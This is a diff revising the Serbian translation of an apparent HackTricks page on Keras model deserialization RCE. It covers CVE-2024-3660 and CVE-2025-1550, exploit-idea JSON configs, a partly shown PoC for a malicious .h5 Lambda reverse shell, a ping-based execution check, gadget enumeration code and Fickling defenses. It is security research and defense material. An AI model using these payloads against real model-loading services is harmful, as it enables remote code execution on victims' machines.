@@ -1,19 +1,19 @@
-# Keras Model Deserialization RCE and Gadget Hunting
+# <span class="translation-source-anchor" id="keras-model-deserialization-rce-and-gadget-hunting"></span>RCE pri deserijalizaciji Keras modela i potraga za gadžetima
 
 {{#include ../banners/hacktricks-training.md}}
 
-Ova stranica sumira praktične tehnike eksploatacije Keras pipeline-a za deserijalizaciju modela, objašnjava interne detalje izvornog .keras formata i površinu napada, i pruža istraživački alat za pronalaženje ranjivosti u datotekama modela (MFV) i gadgeta nakon ispravki.
+Ova stranica sažima praktične tehnike eksploatacije procesa deserijalizacije Keras modela, objašnjava interne detalje izvornog formata .keras i površinu napada, te pruža istraživački alat za pronalaženje ranjivosti u datotekama modela (MFV) i gadžeta nakon ispravke.
 
-## Interni detalji .keras formata modela
+## <span class="translation-source-anchor" id="keras-model-format-internals"></span>Interni detalji formata .keras modela
 
-.keras datoteka je ZIP arhiva koja sadrži najmanje:<sup>[[1]](#references)</sup>
-- metadata.json – opšte informacije (npr. verzija Keras-a)
+Datoteka .keras je ZIP arhiva koja sadrži najmanje:<sup>[[1]](#references)</sup>
+- metadata.json – opšte informacije (npr. verzija Kerasa)
 - config.json – arhitektura modela (primarna površina napada)
-- model.weights.h5 – težine u HDF5 formatu
+- model.weights.h5 – težine u formatu HDF5
 
-config.json pokreće rekurzivnu deserijalizaciju: Keras uvozi module, razrešava klase/funkcije i ponovo sastavlja slojeve/objekte iz rečnika pod kontrolom napadača.<sup>[[1]](#references)</sup>
+config.json pokreće rekurzivnu deserijalizaciju: Keras uvozi module, razrešava klase/funkcije i ponovo konstruiše slojeve/objekte iz rečnika pod kontrolom napadača.<sup>[[1]](#references)</sup>
 
-Primer isečka za Dense objekat sloja:
+Primer isečka za objekat Dense sloja:
 
 ```json
 {
@@ -33,22 +33,22 @@ Primer isečka za Dense objekat sloja:
 }
 ```
 
-Deserijalizacija obavlja:<sup>[[1]](#references)</sup>
-- Uvoz modula i razrešavanje simbola iz ključeva module/class_name
-- Pozivanje from_config(...) ili konstruktora sa kwargs pod kontrolom napadača
-- Rekurziju u ugnježdene objekte (activations, initializers, constraints itd.)
+Deserijalizacija obavlja sledeće:<sup>[[1]](#references)</sup>
+- Uvoz modula i razrešavanje simbola na osnovu ključeva module/class_name
+- Poziv from_config(...) ili konstruktora sa kwargs argumentima pod kontrolom napadača
+- Rekurzivna obrada ugnježdenih objekata (aktivacije, inicijalizatori, ograničenja itd.)
 
-Istorijski, ovo je napadaču koji pravi config.json pružalo tri primitiva:<sup>[[1]](#references)</sup>
-- Kontrolu nad tim koji se moduli uvoze
-- Kontrolu nad tim koje se klase/funkcije razrešavaju
-- Kontrolu nad kwargs prosleđenim konstruktorima/from_config
+Istorijski gledano, ovo je napadaču koji sastavlja config.json pružalo tri mogućnosti:<sup>[[1]](#references)</sup>
+- Kontrola nad tim koji se moduli uvoze
+- Kontrola nad tim koje se klase/funkcije razrešavaju
+- Kontrola nad kwargs argumentima koji se prosleđuju konstruktorima/from_config
 
-## CVE-2024-3660 – RCE putem bytecode-a Lambda sloja
+## <span class="translation-source-anchor" id="cve-2024-3660--lambda-layer-bytecode-rce"></span>CVE-2024-3660 – RCE putem bajtkoda Lambda sloja
 
 Osnovni uzrok:
-- Nasleđena Lambda deserijalizacija rekonstruisala je Python funkciju iz marshaled koda pod kontrolom napadača: `func_load()` base64-dekodira payload, poziva `marshal.loads()` i kreira `FunctionType`. Bytecode dobijene funkcije izvršava se kada se Lambda pozove, a učitavači pre verzije 2.13 nisu sprovodili provere safe-mode za nasleđene formate.<sup>[[3]](#references)[[16]](#references)[[17]](#references)[[18]](#references)</sup>
+- Zastarela deserijalizacija Lambda objekta rekonstruisala je Python funkciju iz maršalizovanog koda pod kontrolom napadača: `func_load()` dekodira payload iz base64 formata, poziva `marshal.loads()` i kreira `FunctionType`. Bajtkod dobijene funkcije izvršava se kada se Lambda pozove, a učitavači pogođeni ovom ranjivošću, pre verzije 2.13, nisu sprovodili provere bezbednog režima za zastarele formate.<sup>[[3]](#references)[[16]](#references)[[17]](#references)[[18]](#references)</sup>
 
-U izvornoj Keras v3 arhivi, Lambda funkcija predstavljena je objektom `__lambda__`, čije polje `code` sadrži base64-kodirani marshaled kod:<sup>[[17]](#references)[[18]](#references)</sup>
+U izvornoj Keras v3 arhivi, funkcija Lambda predstavljena je objektom `__lambda__`, čije polje `code` sadrži maršalizovani kod kodiran u base64 formatu:<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```json
 {
@@ -68,19 +68,19 @@ U izvornoj Keras v3 arhivi, Lambda funkcija predstavljena je objektom `__lambda_
 }
 ```
 
-Ublažavanje:
-- Keras podrazumevano primenjuje `safe_mode=True` za izvorni format Keras v3. Serijalizovane Python lambda funkcije u `Lambda` su blokirane, osim ako korisnik izričito ne isključi ovu zaštitu pomoću `safe_mode=False`; ova zaštita ne obuhvata nasleđene formate na isti način.<sup>[[1]](#references)[[16]](#references)[[17]](#references)</sup>
+Mitigation:
+- Keras podrazumevano nameće `safe_mode=True` za izvorni format Keras v3. Serijalizovane Python lambda funkcije u objektu `Lambda` blokirane su, osim ako korisnik izričito ne isključi ovu zaštitu pomoću `safe_mode=False`; ova zaštita ne obuhvata zastarele formate na isti način.<sup>[[1]](#references)[[16]](#references)[[17]](#references)</sup>
 
-Napomene:
-- Nasleđeni formati (starija HDF5 čuvanja) ili starije baze koda možda ne primenjuju savremene provere, pa napadi tipa „downgrade“ i dalje mogu da uspeju kada žrtve koriste starije učitavače.
+Notes:
+- Zastareli formati (starija HDF5 čuvanja) ili starije baze koda možda ne sprovode savremene provere, pa napadi tipa „vraćanja na stariju verziju” i dalje mogu uspeti kada žrtve koriste starije učitavače.
 
-## CVE-2025-1550 – Uvoz proizvoljnih modula u Keras 3.0.0–3.8.x
+## <span class="translation-source-anchor" id="cve-2025-1550--arbitrary-module-import-in-keras-30038x"></span>CVE-2025-1550 – proizvoljan uvoz modula u Keras-u 3.0.0–3.8.x
 
 Osnovni uzrok:
-- `_retrieve_class_or_fn` je koristio `importlib.import_module(module)` nad stringovima modula koje kontroliše napadač, a koji potiču iz `config.json`.
-- Uticaj: Napravljena `.keras` arhiva mogla je da navede `Model.load_model()` da uveze Python module i funkcije koje je izabrao napadač, uz neželjene efekte pri uvozu i argumente koje kontroliše napadač, čak i kada je `safe_mode=True`.<sup>[[1]](#references)[[4]](#references)</sup>
+- `_retrieve_class_or_fn` je koristio `importlib.import_module(module)` nad nizovima modula pod kontrolom napadača iz datoteke `config.json`.
+- Uticaj: Napravljena `.keras` arhiva mogla je da navede `Model.load_model()` da uveze module i funkcije koje je izabrao napadač, uz neželjena dejstva pri uvozu i argumente pod kontrolom napadača, čak i kada je `safe_mode=True`.<sup>[[1]](#references)[[4]](#references)</sup>
 
-Ideja za exploit:
+Ideja za iskorišćavanje:
 
 ```json
 {
@@ -90,16 +90,16 @@ Ideja za exploit:
 }
 ```
 
-Poboljšanja bezbednosti (Keras ≥ 3.9):<sup>[[1]](#references)[[2]](#references)</sup>
-- Dozvoljena lista modula: uvoz je ograničen na module iz zvaničnog ekosistema: keras, keras_hub, keras_cv, keras_nlp
-- Bezbedni režim podrazumevano: safe_mode=True blokira nebezbedno učitavanje serijalizovanih funkcija Lambda
-- Osnovna provera tipova: deserijalizovani objekti moraju da odgovaraju očekivanim tipovima
+Bezbednosna poboljšanja (Keras ≥ 3.9):<sup>[[1]](#references)[[2]](#references)</sup>
+- Lista dozvoljenih modula: uvoz je ograničen na module zvaničnog ekosistema: keras, keras_hub, keras_cv, keras_nlp
+- Podrazumevani bezbedni režim: safe_mode=True blokira nebezbedno učitavanje serijalizovanih funkcija Lambda
+- Osnovna provera tipova: deserializovani objekti moraju da odgovaraju očekivanim tipovima
 
-## Praktična eksploatacija: TensorFlow-Keras HDF5 (.h5) Lambda RCE
+## <span class="translation-source-anchor" id="practical-exploitation-tensorflow-keras-hdf5-h5-lambda-rce"></span>Praktično iskorišćavanje: RCE preko Lambda sloja u TensorFlow-Keras HDF5 fajlu (.h5)
 
-Nasleđene TensorFlow-Keras instalacije i dalje mogu da prihvataju HDF5 datoteke modela (`.h5`). Ako napadač može da otpremi model koji server kasnije učitava ili nad njim pokreće inference, ranjiv loader može da deserijalizuje Lambda sloj koji sadrži Python kod pod kontrolom napadača, a taj kod zatim može da se izvrši u toku rada modela aplikacije.<sup>[[3]](#references)[[7]](#references)[[16]](#references)</sup>
+Starije primene TensorFlow-Keras-a možda i dalje prihvataju HDF5 fajlove modela (`.h5`). Ako napadač može da otpremi model koji server kasnije učitava ili koristi za inferenciju, ranjivi učitavač može da deserijalizuje Lambda sloj koji sadrži Python kod pod kontrolom napadača, koji se zatim može izvršiti u okviru toka rada aplikacije sa modelom.<sup>[[3]](#references)[[7]](#references)[[16]](#references)</sup>
 
-Minimalni PoC za pravljenje zlonamerne .h5 datoteke čiji Lambda izvršava reverse shell kada cilj pozove model:
+Minimalni PoC za pravljenje zlonamernog .h5 fajla čiji Lambda sloj pokreće obrnuti shell kada ciljna mašina pozove model:
 
 ```python
 import tensorflow as tf
@@ -117,22 +117,22 @@ m.save("exploit.h5")  # legacy HDF5 container
 ```
 
 Napomene i saveti za pouzdanost:
-- Tačke okidanja razlikuju se u zavisnosti od formata i toka rada; u referentnom tekstu je primećeno da se payload izvršio dva puta tokom predikcije. Tretirajte sporedne efekte kao ponovljive i pravite payload-ove idempotentnim.<sup>[[7]](#references)</sup>
-- Fiksiranje verzija: uskladite TF/Keras/Python verzije sa žrtvinim okruženjem da biste izbegli nepodudaranja u serijalizaciji. Na primer, napravite artefakte u Python-u 3.8 sa TensorFlow 2.13.1 ako cilj koristi te verzije.<sup>[[7]](#references)</sup>
-- Brza replikacija okruženja:
+- Tačke pokretanja se razlikuju u zavisnosti od formata i toka rada; u opisanom slučaju, payload se izvršio dva puta tokom predviđanja. Pretpostavite da se neželjena dejstva mogu ponoviti i napravite payload-e tako da budu idempotentni.<sup>[[7]](#references)</sup>
+- Zaključavanje verzija: uskladite verzije TF/Keras/Python okruženja žrtve da biste izbegli nepodudaranja pri serijalizaciji. Na primer, napravite artefakte u Python-u 3.8 sa TensorFlow-om 2.13.1 ako cilj koristi te verzije.<sup>[[7]](#references)</sup>
+- Brzo preslikavanje okruženja:
 
 ```dockerfile
 FROM python:3.8-slim
 RUN pip install tensorflow-cpu==2.13.1
 ```
 
-- Validacija: bezopasan payload poput `os.system("ping -c 1 YOUR_IP")` pomaže da se potvrdi izvršavanje (npr. posmatranjem ICMP sa tcpdump-om) pre prelaska na reverse shell.<sup>[[7]](#references)</sup>
+- Provera: bezopasan payload kao što je os.system("ping -c 1 YOUR_IP") pomaže da se potvrdi izvršavanje (npr. praćenjem ICMP saobraćaja pomoću tcpdump-a) pre prelaska na obrnuti shell.<sup>[[7]](#references)</sup>
 
-## Površina gadget-a nakon ispravke unutar allowlist-e
+## <span class="translation-source-anchor" id="post-fix-gadget-surface-inside-allowlist"></span>Površina za gadgete nakon ispravke unutar liste dozvoljenih
 
-Čak i uz Keras allowlist modula i safe mode, dozvoljene funkcije mogu izazvati sporedne efekte. Na primer, `keras.utils.get_file` preuzima URL i upisuje ga u konfigurisanu lokaciju keša, zbog čega je kandidat za analizu gadget-a.<sup>[[1]](#references)[[19]](#references)</sup>
+Čak i uz Keras-ovu listu dozvoljenih modula i bezbedni režim, dozvoljeni pozivi mogu da izazovu neželjena dejstva. Na primer, `keras.utils.get_file` preuzima URL i upisuje sadržaj na podešenu lokaciju keša, zbog čega je mogući kandidat za analizu kao gadget.<sup>[[1]](#references)[[19]](#references)</sup>
 
-Kandidat za Lambda konfiguraciju (proverite potpis poziva u kontrolisanom testu):
+Moguća Lambda konfiguracija (proverite potpis poziva u kontrolisanom testu):
 
 ```json
 {
@@ -155,21 +155,21 @@ Kandidat za Lambda konfiguraciju (proverite potpis poziva u kontrolisanom testu)
 ```
 
 Važno ograničenje:
-- `Lambda.call()` uvek prosleđuje ulaz modela kao prvi pozicioni argument, a konfigurisane `arguments` kao argumente sa ključnim rečima. Za `get_file`, ta poziciona vrednost popunjava `fname`; nepodudaranje između tenzora i putanje može dovesti do toga da ovaj kandidat ne uspe pre bilo kakvog preuzimanja, pa ovo nije zagarantovano funkcionalan gadget.<sup>[[1]](#references)[[16]](#references)[[19]](#references)</sup>
+- `Lambda.call()` uvek prosleđuje ulaz modela kao prvi pozicioni argument, a podešeni `arguments` kao argumente po imenu. Za `get_file`, ta poziciona vrednost popunjava `fname`; nepodudaranje tenzora i putanje može dovesti do toga da ovaj kandidat ne uspe pre bilo kakvog preuzimanja, tako da ne predstavlja garantovano funkcionalan gadžet.<sup>[[1]](#references)[[16]](#references)[[19]](#references)</sup>
 
-## Allowlisting uvoza za ML pickle za AI/ML modele (Fickling)
+## <span class="translation-source-anchor" id="ml-pickle-import-allowlisting-for-aiml-models-fickling"></span>Dozvoljavanje uvoza za ML pickle datoteke za AI/ML modele (Fickling)
 
-Mnogi formati AI/ML modela (PyTorch `.pt`/`.pth`/`.ckpt`, joblib/scikit-learn artefakti i drugi Python-native formati) sadrže Python pickle podatke. Gore navedena zastarela Keras Lambda putanja umesto toga koristi marshaled bajtkod funkcije, pa predstavlja zaseban rizik pri deserijalizaciji. Pickle opcodes mogu da pokrenu ponašanje pod kontrolom napadača tokom deserijalizacije, uključujući izmenu modela ili RCE, a jednostavni skeneri mogu da propuste nove ili nenavedene opasne uvoze.<sup>[[7]](#references)[[8]](#references)[[14]](#references)[[18]](#references)</sup>
+Mnogi formati AI/ML modela (PyTorch `.pt`/`.pth`/`.ckpt`, joblib/scikit-learn artefakti i drugi izvorni Python formati) sadrže Python pickle podatke. Gorenavedena zastarela putanja Keras Lambda umesto toga koristi bajtkod funkcija u marshaled formatu, pa predstavlja zaseban rizik od deserijalizacije. Pickle opkodovi mogu da pokrenu ponašanje pod kontrolom napadača tokom deserijalizacije, uključujući neovlašćenu izmenu modela ili RCE, a jednostavni skeneri mogu da propuste nove ili nenavedene opasne uvoze.<sup>[[7]](#references)[[8]](#references)[[14]](#references)[[18]](#references)</sup>
 
-Praktična odbrana fail-closed pristupom jeste da se zakači Python pickle deserializer i da se tokom unpicklinga dozvoli samo provereni skup bezopasnih uvoza povezanih sa ML-om. Fickling, koji je napravio Trail of Bits, primenjuje ovu politiku i dolazi sa pažljivo sastavljenom allowlistom ML uvoza zasnovanom na hiljadama javnih Hugging Face pickle datoteka.<sup>[[8]](#references)[[13]](#references)</sup>
+Praktična odbrana koja podrazumevano odbija sve jeste da se zakači Python pickle deserijalizator i da se tokom raspakivanja dozvoli samo proveren skup bezopasnih uvoza povezanih sa ML-om. Fickling, koji je razvio Trail of Bits, primenjuje ovu politiku i isporučuje pažljivo sastavljenu listu dozvoljenih ML uvoza, zasnovanu na hiljadama javnih Hugging Face pickle datoteka.<sup>[[8]](#references)[[13]](#references)</sup>
 
-Bezbednosni model za „bezbedne“ uvoze (intuicije izvedene iz istraživanja i prakse): simboli uvezeni pomoću pickle-a moraju istovremeno da ispunjavaju sledeće uslove:<sup>[[8]](#references)</sup>
-- Ne izvršavaju kod niti uzrokuju njegovo izvršavanje (bez objekata kompajliranog/izvornog koda, pokretanja shell-a, hook-ova itd.)
-- Ne mogu da dohvate/postave proizvoljne atribute ili stavke
-- Ne mogu da uvoze druge Python objekte iz pickle VM-a niti da pribave reference na njih
-- Ne mogu da pokreću sekundarne deserializere (npr. marshal, ugnježdeni pickle), čak ni indirektno
+Bezbednosni model za „bezbedne“ uvoze (intuicije sažete iz istraživanja i prakse): simboli koje koristi pickle datoteka moraju istovremeno da:<sup>[[8]](#references)</sup>
+- Ne izvršavaju kod niti pokreću izvršavanje (bez objekata kompajliranog ili izvornog koda, pokretanja komandne linije, kuka itd.)
+- Ne pribavljaju niti postavljaju proizvoljne atribute ili stavke
+- Ne uvoze niti pribavljaju reference na druge Python objekte iz pickle virtuelne mašine
+- Ne pokreću nikakve sekundarne deserijalizatore (npr. marshal, ugnježdeni pickle), čak ni posredno
 
-Omogućite Fickling zaštite što ranije pri pokretanju procesa, kako bi se proveravalo svako učitavanje pickle-a koje obavljaju framework-i (`torch.load`, `joblib.load` itd.):<sup>[[9]](#references)</sup>
+Omogućite Fickling zaštitu što ranije pri pokretanju procesa kako bi se proverilo svako učitavanje pickle datoteka koje obavljaju okviri (torch.load, joblib.load itd.):<sup>[[9]](#references)</sup>
 
 ```python
 import fickling
@@ -178,7 +178,7 @@ fickling.hook.activate_safe_ml_environment()
 ```
 
 Operativni saveti:
-- Možete privremeno da onemogućite/ponovo omogućite hooks gde je potrebno:<sup>[[9]](#references)</sup>
+- Po potrebi možete privremeno da isključite i ponovo uključite kuke:<sup>[[9]](#references)</sup>
 
 ```python
 fickling.hook.deactivate_safe_ml_environment()
@@ -186,7 +186,7 @@ fickling.hook.deactivate_safe_ml_environment()
 fickling.hook.activate_safe_ml_environment()
 ```
 
-- Ako je proveren model blokiran, proširite allowlist za svoje okruženje nakon što pregledate simbole:<sup>[[9]](#references)</sup>
+- Ako je poznati ispravan model blokiran, nakon provere simbola proširite listu dozvoljenih za svoje okruženje:<sup>[[9]](#references)</sup>
 
 ```python
 fickling.hook.activate_safe_ml_environment(also_allow=[
@@ -195,24 +195,24 @@ fickling.hook.activate_safe_ml_environment(also_allow=[
 ])
 ```
 
-- Fickling takođe nudi generičke runtime zaštite ako želite detaljniju kontrolu:<sup>[[9]](#references)</sup>
-  - fickling.always_check_safety() za sprovođenje provera za sve pickle.load()
-  - with fickling.check_safety(): za sprovođenje provera u određenom opsegu
+- Fickling nudi i generičke zaštitne mehanizme tokom izvršavanja ako želite precizniju kontrolu:<sup>[[9]](#references)</sup>
+  - fickling.always_check_safety() za obaveznu proveru svih pickle.load() poziva
+  - with fickling.check_safety(): za ograničenu primenu provera
   - fickling.load(path) / fickling.is_likely_safe(path) za pojedinačne provere
 
-- Kad god je moguće, dajte prednost formatima modela koji ne koriste pickle (npr. SafeTensors).<sup>[[15]](#references)</sup> Ako morate da prihvatate pickle, pokrećite učitavače uz minimalne privilegije, bez izlaznog mrežnog saobraćaja, i primenjujte allowlist.
+- Kad god je moguće, dajte prednost formatima modela koji ne koriste pickle (npr. SafeTensors).<sup>[[15]](#references)</sup> Ako morate da prihvatate pickle datoteke, pokrećite učitavače sa najmanjim potrebnim privilegijama, bez izlaznog mrežnog saobraćaja, i primenjujte listu dozvoljenih uvoza.
 
-Ova strategija koja daje prednost allowlist-u dokazano blokira uobičajene putanje za eksploataciju ML pickle-a, a pritom zadržava visoku kompatibilnost. U ToB benchmarku, Fickling je označio 100% sintetičkih zlonamernih datoteka i dozvolio ~99% čistih datoteka iz vodećih Hugging Face repozitorijuma.<sup>[[8]](#references)[[10]](#references)</sup>
+Ova strategija, koja kao polazište koristi listu dozvoljenih uvoza, dokazano blokira uobičajene putanje eksploatacije ML pickle datoteka, uz visoku kompatibilnost. U ToB-ovom testiranju, Fickling je detektovao 100% sintetičkih zlonamernih datoteka i dozvolio oko 99% ispravnih datoteka iz popularnih Hugging Face repozitorijuma.<sup>[[8]](#references)[[10]](#references)</sup>
 
 
-## Alati za istraživače
+## <span class="translation-source-anchor" id="researcher-toolkit"></span>Alati za istraživače
 
-1) Sistematsko otkrivanje gadget-a u dozvoljenim modulima
+1) Sistematsko otkrivanje gadžeta u dozvoljenim modulima
 
-Nabrojte potencijalne pozive kroz keras, keras_nlp, keras_cv, keras_hub i dajte prednost onima sa sporednim efektima nad datotekama, mrežom, procesima ili okruženjem.<sup>[[1]](#references)</sup>
+Nabrojte moguće pozive kroz keras, keras_nlp, keras_cv, keras_hub i dajte prednost onima koji mogu da izazovu sporedne efekte u vezi sa datotekama/mrežom/procesima/okruženjem.<sup>[[1]](#references)</sup>
 
 <details>
-<summary>Nabrojte potencijalno opasne pozive u Keras modulima sa allowlist-a</summary>
+<summary>Nabrojte potencijalno opasne pozive u dozvoljenim Keras modulima</summary>
 
 ```python
 import importlib, inspect, pkgutil
@@ -259,9 +259,9 @@ print("\n".join(sorted(candidates)[:200]))
 
 </details>
 
-2) Direktno testiranje deserijalizacije (nije potreban .keras arhiv)
+2) Direktno testiranje deserijalizacije (nije potrebna .keras arhiva)
 
-Prosledite posebno pripremljene dict objekte direktno Keras deserializatorima da biste saznali koje parametre prihvataju i uočili sporedne efekte.<sup>[[1]](#references)</sup>
+Prosledite posebno pripremljene rečnike direktno Keras deserijalizatorima da biste utvrdili koje parametre prihvataju i pratili sporedne efekte.<sup>[[1]](#references)</sup>
 
 ```python
 import keras
@@ -287,35 +287,35 @@ cfg = {
 layer = keras.saving.deserialize_keras_object(cfg, safe_mode=True)  # Observe behavior
 ```
 
-3) Testiranje kroz različite verzije i formate
+3) Ispitivanje različitih verzija i formata
 
-Keras postoji u više codebase-ova/generacija sa različitim zaštitnim mehanizmima i formatima:<sup>[[1]](#references)</sup>
-- TensorFlow built-in Keras: tensorflow/python/keras (zastareo, planirano je njegovo uklanjanje)
+Keras postoji u više kodnih baza/generacija sa različitim zaštitnim merama i formatima:<sup>[[1]](#references)</sup>
+- Ugrađeni Keras u TensorFlow-u: tensorflow/python/keras (zastareo, predviđen za uklanjanje)
 - tf-keras: održava se zasebno
-- Multi-backend Keras 3 (zvanični): uveden je nativni .keras format
+- Keras 3 sa podrškom za više pozadinskih okruženja (zvanični): uveden je izvorni format .keras
 
-Ponovite testove kroz različite codebase-ove i formate (.keras naspram legacy HDF5) da biste otkrili regresije ili nedostajuće zaštitne mehanizme.
+Ponovite testove u različitim kodnim bazama i formatima (.keras naspram starog HDF5) da biste otkrili regresije ili nedostajuće zaštitne mere.
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Pronalaženje ranjivosti u Keras deserializaciji modela (huntr blog)](https://blog.huntr.com/hunting-vulnerabilities-in-keras-model-deserialization)
-- [2] [Keras PR #20751 – Dodate provere u serijalizaciju](https://github.com/keras-team/keras/pull/20751)
-- [3] [CVE-2024-3660 – RCE putem deserializacije Keras Lambda](https://nvd.nist.gov/vuln/detail/CVE-2024-3660)
-- [4] [CVE-2025-1550 – Proizvoljan uvoz modula u Keras-u (≤ 3.8)](https://nvd.nist.gov/vuln/detail/CVE-2025-1550)
+- [1] [Otkrivanje ranjivosti u deserijalizaciji Keras modela (huntr blog)](https://blog.huntr.com/hunting-vulnerabilities-in-keras-model-deserialization)
+- [2] [Keras PR #20751 – Dodate provere serijalizacije](https://github.com/keras-team/keras/pull/20751)
+- [3] [CVE-2024-3660 – RCE pri deserijalizaciji Keras Lambda funkcije](https://nvd.nist.gov/vuln/detail/CVE-2024-3660)
+- [4] [CVE-2025-1550 – Uvoz proizvoljnih modula u Keras-u (≤ 3.8)](https://nvd.nist.gov/vuln/detail/CVE-2025-1550)
 - [5] [huntr izveštaj – proizvoljan uvoz #1](https://huntr.com/bounties/135d5dcd-f05f-439f-8d8f-b21fdf171f3e)
 - [6] [huntr izveštaj – proizvoljan uvoz #2](https://huntr.com/bounties/6fcca09c-8c98-4bc5-b32c-e883ab3e4ae3)
-- [7] [HTB Artificial – TensorFlow .h5 Lambda RCE do root pristupa](https://0xdf.gitlab.io/2025/10/25/htb-artificial.html)
-- [8] [Trail of Bits blog – Fickling-ov novi AI/ML pickle skener datoteka](https://blog.trailofbits.com/2025/09/16/ficklings-new-ai/ml-pickle-file-scanner/)
-- [9] [Fickling – Obezbeđivanje AI/ML okruženja (README)](https://github.com/trailofbits/fickling#securing-aiml-environments)
-- [10] [Korpus za benchmark skeniranja pickle datoteka u Fickling-u](https://github.com/trailofbits/fickling/tree/master/pickle_scanning_benchmark)
+- [7] [HTB Artificial – RCE preko TensorFlow .h5 Lambda funkcije do root pristupa](https://0xdf.gitlab.io/2025/10/25/htb-artificial.html)
+- [8] [Blog Trail of Bits – novi skener pickle datoteka za AI/ML, Fickling](https://blog.trailofbits.com/2025/09/16/ficklings-new-ai/ml-pickle-file-scanner/)
+- [9] [Fickling – Zaštita AI/ML okruženja (README)](https://github.com/trailofbits/fickling#securing-aiml-environments)
+- [10] [Korpus za testiranje skeniranja pickle datoteka u Fickling-u](https://github.com/trailofbits/fickling/tree/master/pickle_scanning_benchmark)
 - [11] [Picklescan](https://github.com/mmaitre314/picklescan)
 - [12] [ModelScan](https://github.com/protectai/modelscan)
 - [13] [model-unpickler](https://github.com/goeckslab/model-unpickler)
-- [14] [Pozadina Sleepy Pickle napada](https://blog.trailofbits.com/2024/06/11/exploiting-ml-models-with-pickle-file-attacks-part-1/)
+- [14] [Pozadina napada Sleepy Pickle](https://blog.trailofbits.com/2024/06/11/exploiting-ml-models-with-pickle-file-attacks-part-1/)
 - [15] [Projekat SafeTensors](https://github.com/safetensors/safetensors)
-- [16] [CERT/CC VU#253266 – Keras 2 Lambda slojevi omogućavaju ubacivanje proizvoljnog koda](https://kb.cert.org/vuls/id/253266)
+- [16] [CERT/CC VU#253266 – Keras Lambda slojevi omogućavaju ubacivanje proizvoljnog koda](https://kb.cert.org/vuls/id/253266)
 - [17] [Izvorni kod Keras Lambda sloja (v3.10.0)](https://github.com/keras-team/keras/blob/v3.10.0/keras/src/layers/core/lambda_layer.py)
-- [18] [Izvorni kod Keras Python uslužnih funkcija (v3.10.0)](https://github.com/keras-team/keras/blob/v3.10.0/keras/src/utils/python_utils.py)
-- [19] [Keras `get_file` API](https://keras.io/api/utils/python_utils/#get_file-function)
+- [18] [Izvorni kod Keras Python pomoćnih funkcija (v3.10.0)](https://github.com/keras-team/keras/blob/v3.10.0/keras/src/utils/python_utils.py)
+- [19] [Keras API `get_file`](https://keras.io/api/utils/python_utils/#get_file-function)
 
 {{#include ../banners/hacktricks-training.md}}
